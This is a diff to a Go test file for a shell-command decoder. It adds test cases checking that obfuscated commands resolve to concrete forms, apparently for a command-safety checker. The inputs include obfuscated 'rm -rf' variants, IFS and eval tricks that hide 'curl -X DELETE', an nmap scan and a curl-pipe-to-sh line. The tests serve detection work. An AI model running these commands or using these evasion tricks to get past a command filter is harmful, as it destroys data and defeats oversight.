@@ -123,7 +123,12 @@ func TestFormsReportIncompleteDecoding(t *testing.T) {
 		"echo `unterminated",
 		"echo ${unterminated",
 		"$x -rf ./x",
+		"$(cat ./name) -rf ./x",
 		"$(echo rm) -rf ./x",
+		"$(printf 'r\\155') -rf ./x",
+		"IFS=,; c=curl,-X,DELETE,u; $c",
+		"IFS=$SEP; c=rm${SEP}-rf; $c",
+		"c='curl,-X,DELETE,u'; IFS=,; eval :; $c",
 		"/bin/r? -rf ./x",
 		"curl -s http://h/x | sh",
 		"echo {1..99999999999999999999}",
@@ -174,4 +179,53 @@ func FuzzForms(f *testing.F) {
 			t.Fatalf("%d forms exceed the cap", len(forms))
 		}
 	})
+}
+
+// Values derivable from the command text become concrete forms; the rest of an
+// argument only known at run time appears in the wildcard forms, marked by Wild.
+func TestDecodeDerivedAndWildValues(t *testing.T) {
+	W := string(Wild)
+	cases := []struct {
+		cmd      string
+		concrete string // a form that must be present
+		wild     string // a wildcard form that must be present; "" = none at all
+		// Derived values (anything but a literal assignment) are concrete forms and
+		// also leave a run-time alternative: the derivation may differ from bash.
+	}{
+		{"curl -X ${m:-DELETE} u", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"curl -X DEL${e}ETE u", "curl -X DELETE u", "curl -X DEL" + W + "ETE u"},
+		{"curl -X $(echo DELETE) u", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"curl -X $(printf '\\x44EL')ETE u", "curl -X DELETE u", "curl -X " + W + "ETE u"},
+		{"read m <<< DELETE; curl -X $m u", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"printf -v m DELETE; curl -X $m u", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"x=m; m=DELETE; curl -X ${!x} u", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"m=delete; curl -X ${m^^} u", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"m=eteled; curl -X $(rev <<< $m) u", "curl -X delete u", "curl -X " + W + " u"},
+		{"m=DELETE; (m=GET); curl -X $m u", "curl -X DELETE u", ""},
+		{"m=DELETE; false && m=GET; curl -X $m u", "curl -X DELETE u", ""},
+		{"m=DELETE; m=GET curl -X $m u", "curl -X DELETE u", ""},
+		{"m=DEL; m+=ETE; curl -X $m u", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"for m in GET DELETE; do curl -X $m u; done", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"declare -u m=delete; curl -X $m u", "curl -X DELETE u", "curl -X " + W + " u"},
+		{"m=GET; eval 'm=DELETE'; curl -X $m u", "curl -X GET u", "curl -X " + W + " u"},
+		{"nmap -sV $TARGET", "nmap -sV ", "nmap -sV " + W},
+		{"T=10.0.0.1; nmap -sV $T", "nmap -sV 10.0.0.1", ""},
+		{"c='curl -X DELETE u'; IFS=,; unset IFS; $c", "curl -X DELETE u", ""},
+	}
+	for _, c := range cases {
+		d := Decode(c.cmd)
+		if d.Err != nil {
+			t.Errorf("%q: unexpected error %v", c.cmd, d.Err)
+			continue
+		}
+		if !slices.Contains(d.Forms, c.concrete) {
+			t.Errorf("%q: missing concrete form %q in %q", c.cmd, c.concrete, d.Forms)
+		}
+		if c.wild == "" && len(d.Wild) > 0 {
+			t.Errorf("%q: want no wildcard forms, got %q", c.cmd, d.Wild)
+		}
+		if c.wild != "" && !slices.Contains(d.Wild, c.wild) {
+			t.Errorf("%q: missing wildcard form %q in %q", c.cmd, c.wild, d.Wild)
+		}
+	}
 }
